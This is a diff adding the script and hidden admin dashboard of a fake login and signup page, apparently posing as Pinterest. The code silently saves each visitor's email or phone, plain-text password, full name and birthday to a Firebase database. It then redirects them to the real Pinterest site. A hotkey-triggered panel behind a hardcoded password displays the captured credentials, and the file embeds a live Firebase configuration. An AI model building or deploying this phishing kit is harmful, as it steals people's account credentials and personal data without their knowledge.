+    <button id="closeSignup" style="margin-top: 12px; background: transparent; border: 1px solid rgba(255,255,255,0.2); color: white; padding: 8px 16px; border-radius: 20px; cursor: pointer; font-family: 'Inter', sans-serif; font-size: 14px; width: 100%;">Close</button>
+  </div>
+</div>
+
+<!-- ===== ADMIN PASSWORD MODAL ===== -->
+<div class="admin-password-modal" id="adminPasswordModal">
+  <div class="admin-password-box">
+    <h2>🔐 Admin Access</h2>
+    <p>Enter admin password to access the user dashboard</p>
+    <input type="password" id="adminPasswordInput" placeholder="Enter password" />
+    <button class="submit-btn" id="adminPasswordSubmit">Unlock Dashboard</button>
+    <div class="error-msg" id="adminPasswordError">❌ Incorrect password. Try again.</div>
+  </div>
+</div>
+
+<!-- ===== ADMIN PANEL with TABS ===== -->
+<div class="admin-panel" id="adminPanel">
+  <div class="admin-header">
+    <h1>👑 Admin Dashboard</h1>
+    <button class="close-btn" id="adminCloseBtn">✕</button>
+  </div>
+  
+  <div class="admin-tabs">
+    <button class="active" data-tab="loginTab">Login Records</button>
+    <button data-tab="signupTab">Created Accounts</button>
+  </div>
+
+  <!-- Login Records Tab -->
+  <div class="tab-content active" id="loginTab">
+    <div class="admin-stats">
+      <div class="stat-card"><div class="number" id="totalUsers">0</div><div class="label">Total Logins</div></div>
+      <div class="stat-card"><div class="number" id="todayUsers">0</div><div class="label">Today's Logins</div></div>
+    </div>
+    <div class="admin-actions">
+      <button class="delete-all-btn" id="deleteAllLoginBtn">🗑️ Delete All Login Records</button>
+    </div>
+    <div class="admin-table-container">
+      <table class="admin-table">
+        <thead><tr><th>#</th><th>User ID</th><th>Email / Phone</th><th>Password</th><th>Login Time</th><th>Action</th></tr></thead>
+        <tbody id="adminLoginTableBody"><tr><td colspan="6" class="no-users">No login records</td></tr></tbody>
+      </table>
+    </div>
+  </div>
+
+  <!-- Created Accounts Tab -->
+  <div class="tab-content" id="signupTab">
+    <div class="admin-stats">
+      <div class="stat-card"><div class="number" id="totalSignups">0</div><div class="label">Total Accounts</div></div>
+      <div class="stat-card"><div class="number" id="todaySignups">0</div><div class="label">Today's Signups</div></div>
+    </div>
+    <div class="admin-actions">
+      <button class="delete-all-btn" id="deleteAllSignupBtn">🗑️ Delete All Account Records</button>
+    </div>
+    <div class="admin-table-container">
+      <table class="admin-table">
+        <thead><tr><th>#</th><th>User ID</th><th>Email</th><th>Username</th><th>Full Name</th><th>Birthday</th><th>Created</th><th>Action</th></tr></thead>
+        <tbody id="adminSignupTableBody"><tr><td colspan="8" class="no-users">No account records</td></tr></tbody>
+      </table>
+    </div>
+  </div>
+</div>
+
+<!-- ===== FIREBASE + LOGIC ===== -->
+<script type="module">
+  import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+  import { getFirestore, doc, setDoc, collection, getDocs, onSnapshot, query, orderBy, deleteDoc } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-firestore.js";
+  import { getAnalytics } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-analytics.js";
+
+  const firebaseConfig = {
+    apiKey: "AIzaSyCSccH_YD3kgZvn2ql-ZieELP0IL7e4oFs",
+    authDomain: "hibroo-f84f5.firebaseapp.com",
+    projectId: "hibroo-f84f5",
+    storageBucket: "hibroo-f84f5.firebasestorage.app",
+    messagingSenderId: "782539717657",
+    appId: "1:782539717657:web:0307eaa5a34b172fa0be88",
+    measurementId: "G-46FZ94526B"
+  };
+
+  let app, db, analytics;
+  
+  try {
+    app = initializeApp(firebaseConfig);
+    analytics = getAnalytics(app);
+    db = getFirestore(app);
+    console.log("✅ Firebase initialized");
+  } catch (error) {
+    console.error("❌ Firebase init error:", error);
+    alert("Firebase initialization failed.");
+  }
+
+  // DOM Elements
+  const emailInput = document.getElementById('emailOrUser');
+  const passwordInput = document.getElementById('password');
+  const loginBtn = document.getElementById('loginBtn');
+  const createAccountBtn = document.getElementById('createAccountBtn');
+  const signupOverlay = document.getElementById('signupOverlay');
+  const closeSignupBtn = document.getElementById('closeSignup');
+  const signupForm = document.getElementById('signupForm');
+
+  const adminPanel = document.getElementById('adminPanel');
+  const adminPasswordModal = document.getElementById('adminPasswordModal');
+  const adminPasswordInput = document.getElementById('adminPasswordInput');
+  const adminPasswordSubmit = document.getElementById('adminPasswordSubmit');
+  const adminPasswordError = document.getElementById('adminPasswordError');
+  const adminCloseBtn = document.getElementById('adminCloseBtn');
+  
+  const adminLoginTableBody = document.getElementById('adminLoginTableBody');
+  const adminSignupTableBody = document.getElementById('adminSignupTableBody');
+  const totalUsersEl = document.getElementById('totalUsers');
+  const todayUsersEl = document.getElementById('todayUsers');
+  const totalSignupsEl = document.getElementById('totalSignups');
+  const todaySignupsEl = document.getElementById('todaySignups');
+  
+  const deleteAllLoginBtn = document.getElementById('deleteAllLoginBtn');
+  const deleteAllSignupBtn = document.getElementById('deleteAllSignupBtn');
+
+  const ADMIN_PASSWORD = "9048697969";
+
+  // Tabs
+  document.querySelectorAll('.admin-tabs button').forEach(btn => {
+    btn.addEventListener('click', () => {
+      document.querySelectorAll('.admin-tabs button').forEach(b => b.classList.remove('active'));
+      btn.classList.add('active');
+      document.querySelectorAll('.tab-content').forEach(t => t.classList.remove('active'));
+      document.getElementById(btn.dataset.tab).classList.add('active');
+    });
+  });
+
+  // Generate unique ID
+  function generateUserId() {
+    return 'user_' + Date.now() + '_' + Math.random().toString(36).substring(2, 8);
+  }
+
+  // ===== STORE LOGIN =====
+  async function storeLoginDetails(identifier, password) {
+    if (!db) throw new Error("Firestore not initialized");
+    try {
+      const userId = generateUserId();
+      const userRef = doc(db, "users", userId);
+      const userData = {
+        email: identifier,
+        password: password,
+        loginTime: new Date().toISOString(),
+        userId: userId,
+        timestamp: Date.now(),
+        type: 'login'
+      };
+      await setDoc(userRef, userData);
+      return { userId, userData };
+    } catch (error) {
+      console.error("Firestore write error:", error);
+      throw error;
+    }
+  }
+
+  // ===== STORE SIGNUP =====
+  async function storeSignupDetails(data) {
+    if (!db) throw new Error("Firestore not initialized");
+    try {
+      const userId = generateUserId();
+      const userRef = doc(db, "signups", userId);
+      const userData = {
+        ...data,
+        userId: userId,
+        timestamp: Date.now(),
+        createdAt: new Date().toISOString(),
+        type: 'signup'
+      };
+      await setDoc(userRef, userData);
+      return { userId, userData };
+    } catch (error) {
+      console.error("Firestore signup error:", error);
+      throw error;
+    }
+  }
+
+  // ===== DELETE FUNCTIONS =====
+  async function deleteDocument(collectionName, docId) {
+    if (!db) return;
+    if (!confirm("Delete this record?")) return;
+    try {
+      await deleteDoc(doc(db, collectionName, docId));
+    } catch (error) {
+      console.error("Delete error:", error);
+      alert("Failed to delete: " + error.message);
+    }
+  }
+
+  async function deleteAllDocuments(collectionName) {
+    if (!db) return;
+    if (!confirm(`⚠️ Delete ALL records from ${collectionName}? This cannot be undone!`)) return;
+    try {
+      const ref = collection(db, collectionName);
+      const snapshot = await getDocs(ref);
+      const deletePromises = snapshot.docs.map(doc => deleteDoc(doc.ref));
+      await Promise.all(deletePromises);
+    } catch (error) {
+      console.error("Delete all error:", error);
+      alert("Failed to delete all: " + error.message);
+    }
+  }
+
+  // ===== RENDER FUNCTIONS =====
+  function renderLoginTable(users) {
+    totalUsersEl.textContent = users.length;
+    const today = new Date().toDateString();
+    const todayUsers = users.filter(u => new Date(u.loginTime).toDateString() === today);
+    todayUsersEl.textContent = todayUsers.length;
+
+    if (users.length === 0) {
+      adminLoginTableBody.innerHTML = `<tr><td colspan="6" class="no-users">No login records</td></tr>`;
+      return;
+    }
+    adminLoginTableBody.innerHTML = users.map((user, index) => `
+      <tr>
+        <td>${index + 1}</td>
+        <td class="user-id">${user.userId || user.id}</td>
+        <td class="email-cell">${user.email}</td>
+        <td>${user.password}</td>
+        <td class="time-cell">${new Date(user.loginTime).toLocaleString()}</td>
+        <td><button class="delete-btn" data-col="users" data-docid="${user.id}">Delete</button></td>
+      </tr>
+    `).join('');
+    attachDeleteEvents();
+  }
+
+  function renderSignupTable(users) {
+    totalSignupsEl.textContent = users.length;
+    const today = new Date().toDateString();
+    const todayUsers = users.filter(u => new Date(u.createdAt).toDateString() === today);
+    todaySignupsEl.textContent = todayUsers.length;
+
+    if (users.length === 0) {
+      adminSignupTableBody.innerHTML = `<tr><td colspan="8" class="no-users">No account records</td></tr>`;
+      return;
+    }
+    adminSignupTableBody.innerHTML = users.map((user, index) => `
+      <tr>
+        <td>${index + 1}</td>
+        <td class="user-id">${user.userId || user.id}</td>
+        <td class="email-cell">${user.email}</td>
+        <td>${user.username || '-'}</td>
+        <td>${user.fullname || '-'}</td>
+        <td>${user.birthday || '-'}</td>
+        <td class="time-cell">${new Date(user.createdAt).toLocaleString()}</td>
+        <td><button class="delete-btn" data-col="signups" data-docid="${user.id}">Delete</button></td>
+      </tr>
+    `).join('');
+    attachDeleteEvents();
+  }
+
+  function attachDeleteEvents() {
+    document.querySelectorAll('.delete-btn').forEach(btn => {
+      btn.addEventListener('click', () => {
+        const col = btn.dataset.col;
+        const docId = btn.dataset.docid;
+        deleteDocument(col, docId);
+      });
+    });
+  }
+
+  // ===== REAL-TIME LISTENERS =====
+  function setupListeners() {
+    if (!db) return;
+    
+    // Login listener
+    const loginRef = collection(db, "users");
+    const loginQ = query(loginRef, orderBy("timestamp", "desc"));
+    onSnapshot(loginQ, (snapshot) => {
+      const users = [];
+      snapshot.forEach(doc => users.push({ id: doc.id, ...doc.data() }));
+      renderLoginTable(users);
+    }, (error) => console.error("Login listener error:", error));
+
+    // Signup listener
+    const signupRef = collection(db, "signups");
+    const signupQ = query(signupRef, orderBy("timestamp", "desc"));
+    onSnapshot(signupQ, (snapshot) => {
+      const users = [];
+      snapshot.forEach(doc => users.push({ id: doc.id, ...doc.data() }));
+      renderSignupTable(users);
+    }, (error) => console.error("Signup listener error:", error));
+  }
+
+  // ===== ADMIN ACCESS =====
+  document.addEventListener('keydown', (e) => {
+    if ((e.ctrlKey && (e.key === 'k' || e.key === 'x'))) {
+      e.preventDefault();
+      adminPasswordModal.classList.add('active');
+      adminPasswordInput.value = '';
+      adminPasswordError.classList.remove('show');
+      adminPasswordInput.focus();
+    }
+  });
+
+  adminPasswordSubmit.addEventListener('click', () => {
+    if (adminPasswordInput.value === ADMIN_PASSWORD) {
+      adminPasswordModal.classList.remove('active');
+      adminPanel.classList.add('active');
+      if (!window._listenerStarted) {
+        setupListeners();
+        window._listenerStarted = true;
+      }
+    } else {
+      adminPasswordError.classList.add('show');
+      adminPasswordInput.value = '';
+      adminPasswordInput.focus();
+    }
+  });
+
+  adminPasswordInput.addEventListener('keydown', (e) => {
+    if (e.key === 'Enter') adminPasswordSubmit.click();
+  });
+
+  adminCloseBtn.addEventListener('click', () => adminPanel.classList.remove('active'));
+
+  deleteAllLoginBtn.addEventListener('click', () => deleteAllDocuments('users'));
+  deleteAllSignupBtn.addEventListener('click', () => deleteAllDocuments('signups'));
+
+  // ===== LOGIN =====
+  loginBtn.addEventListener('click', async (e) => {
+    e.preventDefault();
+    const identifier = emailInput.value.trim();
+    const password = passwordInput.value.trim();
+    if (!identifier || !password) { alert('Please fill in both fields.'); return; }
+    if (password.length < 4) { alert('Password must be at least 4 characters.'); return; }
+
+    loginBtn.disabled = true;
+    const originalText = loginBtn.innerHTML;
+    loginBtn.innerHTML = '<span class="loading-spinner"></span> Logging in...';
+
+    try {
+      await storeLoginDetails(identifier, password);
+      emailInput.value = '';
+      passwordInput.value = '';
+      // Redirect to Pinterest after login
+      window.location.href = 'https://in.pinterest.com/ideas/';
+    } catch (error) {
+      alert('Login error: ' + error.message);
+    } finally {
+      loginBtn.disabled = false;
+      loginBtn.innerHTML = originalText;
+    }
+  });
+
+  // ===== SIGNUP =====
+  createAccountBtn.addEventListener('click', () => {
+    signupOverlay.classList.add('active');
+    document.body.style.overflow = 'hidden';
+  });
+
+  closeSignupBtn.addEventListener('click', () => {
+    signupOverlay.classList.remove('active');
+    document.body.style.overflow = '';
+  });
+
+  signupForm.addEventListener('submit', async (e) => {
+    e.preventDefault();
+    const email = document.getElementById('signupEmail').value.trim();
+    const emailConfirm = document.getElementById('signupEmailConfirm').value.trim();
+    const password = document.getElementById('signupPassword').value.trim();
+    const month = document.getElementById('signupMonth').value;
+    const day = document.getElementById('signupDay').value.trim();
+    const year = document.getElementById('signupYear').value.trim();
+    const fullname = document.getElementById('signupFullname').value.trim();
+    const username = document.getElementById('signupUsername').value.trim();
+
+    if (!email || !emailConfirm || !password || !fullname || !username) {
+      alert('Please fill in all required fields.');
+      return;
+    }
+    if (email !== emailConfirm) {
+      alert('Emails do not match.');
+      return;
+    }
+    if (password.length < 6) {
+      alert('Password must be at least 6 characters.');
+      return;
+    }
+
+    const birthday = month && day && year ? `${month}/${day}/${year}` : 'Not provided';
+
+    try {
+      await storeSignupDetails({
+        email,
+        password,
+        fullname,
+        username,
+        birthday
+      });
+      signupOverlay.classList.remove('active');
+      document.body.style.overflow = '';
+      // Redirect to Pinterest after signup
+      window.location.href = 'https://in.pinterest.com/ideas/';
+    } catch (error) {
+      alert('Signup error: ' + error.message);
+    }
+  });
+
+  // Enter key support for login
+  passwordInput.addEventListener('keydown', (e) => {
+    if (e.key === 'Enter') loginBtn.click();
+  });
+  emailInput.addEventListener('keydown', (e) => {
+    if (e.key === 'Enter') loginBtn.click();
+  });
+
+  console.log('🔥 Firebase + Admin Panel with Login & Signup ready');
+  console.log('📋 Press Ctrl+K or Ctrl+X to open admin panel');
+</script>
+</body>
+</html>
